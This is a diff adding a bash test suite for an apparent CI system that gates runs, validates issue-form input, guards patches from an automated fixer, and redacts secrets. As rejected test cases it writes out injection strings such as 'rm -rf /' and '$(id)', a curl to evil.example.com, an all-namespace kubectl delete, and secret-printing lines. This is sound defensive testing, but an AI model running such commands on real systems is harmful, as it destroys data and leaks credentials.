@@ -1,0 +1,159 @@
+#!/usr/bin/env bash
+# Tests that need no cluster and no secrets (test plan T1-T5).
+# Usage: bash tests/run.sh
+set -uo pipefail
+HERE=$(cd "$(dirname "$0")" && pwd)
+ROOT=$(cd "$HERE/.." && pwd)
+TMP=$(mktemp -d); trap 'rm -rf "$TMP"' EXIT
+pass=0; failn=0
+ok() { pass=$((pass + 1)); echo "ok   $*"; }
+bad() { failn=$((failn + 1)); echo "FAIL $*"; }
+check() { local name=$1; shift; if "$@"; then ok "$name"; else bad "$name"; fi; }
+
+# ---------------------------------------------------------------- T1 gate
+t1() { # t1 NAME EXPECTED_RC ISSUE EVENTS PERMS
+  local d=$TMP/t1-$1; mkdir -p "$d"
+  echo "$3" > "$d/i.json"; echo "$4" > "$d/e.json"; echo "$5" > "$d/p.json"
+  local rc=0
+  python3 -I "$ROOT/scripts/gate.py" --issue-json "$d/i.json" --events-json "$d/e.json" --permission-json "$d/p.json" > "$d/out" || rc=$?
+  check "T1 gate: $1 (rc $rc, $(jq -r .reason "$d/out"))" [ "$rc" = "$2" ]
+}
+open='{"state":"open","labels":[{"name":"agent/oce-test"}]}'
+human='[{"id":1,"event":"labeled","label":{"name":"agent/oce-test"},"actor":{"login":"alice","type":"User"}}]'
+botev='[{"id":1,"event":"labeled","label":{"name":"agent/oce-test"},"actor":{"login":"x[bot]","type":"Bot"}}]'
+write='{"alice":{"user":{"permissions":{"push":true}}}}'
+read='{"alice":{"user":{"permissions":{"pull":true}}}}'
+t1 valid 0 "$open" "$human" "$write"
+t1 bot-labeler 3 "$open" "$botev" "$write"
+t1 read-only-labeler 3 "$open" "$human" "$read"
+t1 closed-issue 3 '{"state":"closed","labels":[{"name":"agent/oce-test"}]}' "$human" "$write"
+t1 missing-label 3 '{"state":"open","labels":[]}' "$human" "$write"
+t1 pull-request 3 '{"state":"open","pull_request":{},"labels":[{"name":"agent/oce-test"}]}' "$human" "$write"
+t1 latest-grant-wins 3 "$open" '[{"id":1,"event":"labeled","label":{"name":"agent/oce-test"},"actor":{"login":"alice","type":"User"}},{"id":2,"event":"labeled","label":{"name":"agent/oce-test"},"actor":{"login":"mallory","type":"User"}}]' "$write"
+
+# ---------------------------------------------------------------- T2 issue form
+t2() { # t2 NAME EXPECTED_RC BODY [EXPECTED_LINE]
+  printf '%s\n' "$3" > "$TMP/body"
+  local rc=0 out; out=$(python3 -I "$ROOT/scripts/parse-issue.py" "$TMP/body" 2>/dev/null) || rc=$?
+  if [ "$rc" = "$2" ] && { [ -z "${4:-}" ] || printf '%s\n' "$out" | grep -qxF -- "$4"; }; then ok "T2 input: $1"; else bad "T2 input: $1 (rc $rc: $out)"; fi
+}
+t2 empty-form-defaults 0 $'### OCE image channel\n\n_No response_\n\n### OCE commit\n\n_No response_' 'OCE_CHANNEL=latest'
+t2 commit 0 $'### OCE commit\n\nabcdef1234' 'OCE_COMMIT=abcdef1234'
+t2 shell-injection 2 $'### OCE image channel\n\nlatest; rm -rf /'
+t2 command-subst 2 $'### OCE commit\n\n$(id)'
+t2 long-channel 2 "### OCE image channel
+
+$(printf 'a%.0s' $(seq 1 40))"
+t2 bad-email 2 $'### SSO users\n\nalice@example.com bob'
+t2 good-emails 0 $'### SSO users\n\nalice@example.com, bob@example.org' 'OCE_SSO_USERS=alice@example.com bob@example.org'
+t2 envoy-bad 2 $'### Envoy version\n\n1.2.3 && curl x'
+t2 newline-in-value 2 $'### OCE image channel\n\nlatest\nOCE_COMMIT=deadbeef'
+
+# ---------------------------------------------------------------- T4 patch guard
+G=$ROOT/scripts/guard-patch.sh
+gp() { # gp NAME EXPECTED(allow|reject) PATH ADDED_LINE [REMOVED_LINE]
+  local p=$TMP/p.diff
+  {
+    printf -- '--- a/%s\n+++ b/%s\n@@ -1,2 +1,2 @@\n context\n' "$3" "$3"
+    if [ -n "${5:-}" ]; then printf -- '-%s\n' "$5"; else printf -- '-old\n'; fi
+    printf -- '+%s\n' "$4"
+  } > "$p"
+  local rc=0; "$G" "$p" >/dev/null 2>&1 || rc=$?
+  if { [ "$2" = allow ] && [ $rc = 0 ]; } || { [ "$2" = reject ] && [ $rc = 4 ]; }; then ok "T4 guard: $1"; else bad "T4 guard: $1 (rc $rc)"; fi
+}
+gp allowed-fix allow install-oce.sh '  helm upgrade --install "$RELEASE" "$chart" --wait'
+gp allowed-knowledge allow knowledge/gotchas.md '- new gotcha'
+gp workflow-path reject .github/workflows/oce-test.yml 'run: echo hi'
+gp controller-path reject scripts/run-oce-test.sh 'MAX_ROUNDS=99'
+gp guard-path reject scripts/guard-patch.sh 'exit 0'
+gp nested-path reject sub/install-oce.sh 'echo hi'
+gp dotdot-path reject 'knowledge/../scripts/run-oce-test.sh' 'x'
+gp set-x reject install-oce.sh 'set -x'
+gp set-ex reject install-oce.sh 'set -euxo pipefail'
+gp eval reject install-oce.sh 'eval "$cmd"'
+gp print-secret reject install-oce.sh 'echo "secret is $KEYCLOAK_ADMIN_CLIENT_SECRET"'
+gp cat-sa-file reject install-oce.sh 'cat "$SA_FILE"'
+gp literal-url reject install-oce.sh 'curl -s https://evil.example.com/x'
+gp all-ns-delete reject install-oce.sh 'kubectl delete ns --all -A'
+gp hsctl-write reject install-oce.sh 'hsctl create serviceAccount x'
+gp drop-confirm reject install-oce.sh 'true' '  [ "${CONFIRM:-}" = "yes" ] || die "set CONFIRM=yes to uninstall"'
+gp drop-context reject install-oce.sh 'true' "  case \"\$ctx\" in *oce-test*) ;; *) die \"context '\$ctx' is not oce-test\";; esac"
+gp drop-umask reject install-oce.sh 'true' 'umask 077'
+gp weak-chmod reject install-oce.sh 'chmod 666 "$f"'
+# size cap
+{ printf -- '--- a/install-oce.sh\n+++ b/install-oce.sh\n@@ -1,1 +1,200 @@\n'; for i in $(seq 1 200); do echo "+# line $i"; done; } > "$TMP/big.diff"
+rc=0; "$G" "$TMP/big.diff" >/dev/null 2>&1 || rc=$?; check "T4 guard: size cap" [ $rc = 4 ]
+rc=0; : > "$TMP/empty.diff"; "$G" "$TMP/empty.diff" >/dev/null 2>&1 || rc=$?; check "T4 guard: empty patch" [ $rc = 4 ]
+
+# ---------------------------------------------------------------- T3 + T5 controller
+# A throwaway git copy of the repository, so patches can be applied.
+mkrepo() {
+  local r=$TMP/repo-$1
+  mkdir -p "$r"
+  (cd "$ROOT" && tar --exclude=.git -cf - .) | (cd "$r" && tar -xf -)
+  git -C "$r" init -q && git -C "$r" add -A && git -C "$r" -c user.name=t -c user.email=t@t commit -qm base
+  echo "$r"
+}
+ctl() { # ctl NAME [ENV...] -> runs run + cleanup in a fresh repo; sets R, W, RC
+  local name=$1; shift
+  R=$(mkrepo "$name"); W=$TMP/work-$name; RC=0
+  env ISSUE=42 WORK_DIR="$W" STUB_REPO="$R" OCE_INSTALL_SCRIPT="$HERE/fixtures/stub-install.sh" \
+    OCE_FIXER_CMD="bash $HERE/fixtures/stub-fixer.sh" "$@" \
+    bash "$R/scripts/run-oce-test.sh" run > "$TMP/$name.out" 2>&1 || RC=$?
+  env ISSUE=42 WORK_DIR="$W" STUB_REPO="$R" OCE_INSTALL_SCRIPT="$HERE/fixtures/stub-install.sh" "$@" \
+    bash "$R/scripts/run-oce-test.sh" cleanup >> "$TMP/$name.out" 2>&1 || true
+}
+st() { jq -r "$1" "$W/state.json"; }
+
+ctl fix-then-pass STUB_FIXER=fix
+check "T3 fix: PASS in round 2" [ "$RC" = 0 -a "$(st .result)" = PASS -a "$(st .rounds)" = 2 ]
+check "T3 fix: patch applied to the repo" grep -q STUB_FIXED "$R/install-oce.sh"
+check "T3 fix: finding file written" test -f "$R/knowledge/findings/2026-12-17-stub.md"
+check "T3 fix: resumed at the failed step" grep -q 'FROM=install' "$W/run-dir/calls"
+check "T3 fix: install deleted" jq -e '.gone and .delete_exit == 0' "$W/cleanup.json" >/dev/null
+
+ctl no-fixer OCE_FIXER_CMD=
+check "T3 no fixer: FAIL after round 1" [ "$RC" != 0 -a "$(st .result)" = FAIL -a "$(st .rounds)" = 1 ]
+check "T3 no fixer: failed step recorded" [ "$(st .failed_step)" = install ]
+check "T3 no fixer: install deleted" jq -e .gone "$W/cleanup.json" >/dev/null
+
+ctl bad-patches STUB_FIXER=bad
+check "T3 bad patch: stops at 3 rounds" [ "$(st .result)" = FAIL -a "$(st .rounds)" = 3 ]
+check "T3 bad patch: 2 rejected fixes, none applied" [ "$(jq -s '[.[]|select(.rejected)]|length' "$W/fixes.jsonl")" = 2 ]
+check "T3 bad patch: script unchanged" git -C "$R" diff --quiet -- scripts
+check "T3 bad patch: install called 3 times" [ "$(wc -l < "$W/run-dir/calls" | tr -d ' ')" = 3 ]
+
+ctl upstream STUB_FIXER=upstream
+check "T3 upstream: stops after round 1 with the cause" [ "$(st .rounds)" = 1 ] && grep -q 'not a script problem: upstream' "$W/state.json" && ok "T3 upstream: reason says upstream" || bad "T3 upstream: reason"
+
+ctl crash STUB_FIXER=crash
+check "T3 fixer crash: FAIL, no loop" [ "$(st .result)" = FAIL -a "$(st .rounds)" = 1 ]
+
+t0=$(date +%s)
+ctl deadline STUB_SLEEP=30 OCE_DEADLINE_SECONDS=3
+el=$(( $(date +%s) - t0 ))
+check "T3 deadline: FAIL on the time limit" [ "$(st .result)" = FAIL ]
+check "T3 deadline: install killed with 124" [ "$(cut -f2 "$W/rounds.tsv" | head -1)" = 124 ]
+check "T3 deadline: stopped in time (${el}s < 25s)" [ "$el" -lt 25 ]
+check "T3 deadline: install still deleted" jq -e .gone "$W/cleanup.json" >/dev/null
+
+# T5: a planted secret must not reach the fixer, the report or the PR body.
+CAN=$TMP/canary; printf 'CANARY-s3cr3t-%s' "$RANDOM$RANDOM" > "$CAN"
+printf '{"credential":{"client_secret":"JSONCANARY-%s"}}' "$RANDOM$RANDOM" > "$TMP/sa.json"
+SEEN=$TMP/seen.log; : > "$SEEN"
+ctl canary STUB_FIXER=fix STUB_CANARY_FILE="$CAN" STUB_SEEN_LOG="$SEEN" OCE_REDACT_FILES="$CAN:$TMP/sa.json"
+check "T5 canary: the failing log line reached the fixer (redacted)" grep -q "client_secret used: \[REDACTED\]" "$SEEN"
+check "T5 canary: fixer input is clean" sh -c "! grep -qF '$(cat "$CAN")' '$SEEN'"
+check "T5 canary: fixer input shows the redaction" grep -q REDACTED "$SEEN"
+# Force a FAIL report so the failed-step log is printed in the comment.
+jq '.result="FAIL" | .failed_step="install"' "$W/state.json" > "$W/s2" && mv "$W/s2" "$W/state.json"
+OCE_REDACT_FILES="$CAN:$TMP/sa.json" bash "$R/scripts/render-report.sh" "$W" https://run https://pr > "$TMP/comment.md"
+check "T5 canary: report is clean" sh -c "! grep -qF '$(cat "$CAN")' '$TMP/comment.md'"
+check "T5 canary: report shows the failed lines" grep -q 'values key missing' "$TMP/comment.md"
+printf 'token %s and %s and eyJabcdefghij.eyJabcdefghij.abcdefghijkl\n' "$(cat "$CAN")" "$(jq -r .credential.client_secret "$TMP/sa.json")" |
+  OCE_REDACT_FILES="$CAN:$TMP/sa.json" python3 -I "$ROOT/scripts/redact.py" > "$TMP/r.txt"
+check "T5 redact: file, JSON value and JWT removed" sh -c "! grep -qE 'CANARY|eyJ' '$TMP/r.txt'"
+
+echo
+echo "$pass passed, $failn failed"
+[ "$failn" = 0 ]
